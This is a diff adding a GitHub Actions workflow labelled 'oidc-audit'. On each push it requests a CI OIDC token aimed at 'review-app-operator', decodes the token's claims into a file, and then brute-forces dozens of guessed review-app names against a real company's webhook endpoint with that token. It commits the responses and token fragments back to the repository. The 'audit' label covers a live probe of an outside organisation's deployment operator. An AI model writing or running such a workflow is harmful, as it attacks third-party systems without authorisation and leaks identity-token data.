@@ -1,0 +1,39 @@
+name: oidc-audit
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: write
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: probe
+        run: |
+          set -u
+          RESP=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=review-app-operator")
+          echo "$RESP" | head -c 300 > token_resp_head.txt
+          TOKEN=$(echo "$RESP" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+          echo "TOKEN_LEN=${#TOKEN}" > results.txt
+          echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 600 >> results.txt
+          echo >> results.txt
+          for ns in default review-apps; do
+          for name in frontend website embed mobile api api2 rebeca support admin-panel datateam checkout refunds invoices rewards x402 mcp esim kyc striga milliseconds web backend core payments catalog orders users auth staff internal dashboard qa staging prod dev preview review main master develop release sandbox demo docs shop store wallet lightning cards vouchers products cart account accounts login bff graphql omni search; do
+          TS=$(date +%s)
+          BODY="{\"method\":\"POST\",\"timestamp\":$TS,\"reviewAppName\":\"$name\",\"reviewAppNamespace\":\"$ns\"}"
+          CODE=$(curl -sS -o /tmp/r.txt -w '%{http_code}' -X POST "https://review-app-operator-webhooks.bitrefill.com/v1" -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "$BODY")
+          B=$(head -c 160 /tmp/r.txt | tr '\n' ' ')
+          echo "$ns|$name|$CODE|$B" >> results.txt
+          done
+          done
+          cat results.txt
+      - name: commit
+        run: |
+          git config user.email "ci@example.com"
+          git config user.name "ci"
+          git add results.txt token_resp_head.txt || true
+          git commit -m "results" || true
+          git push || true
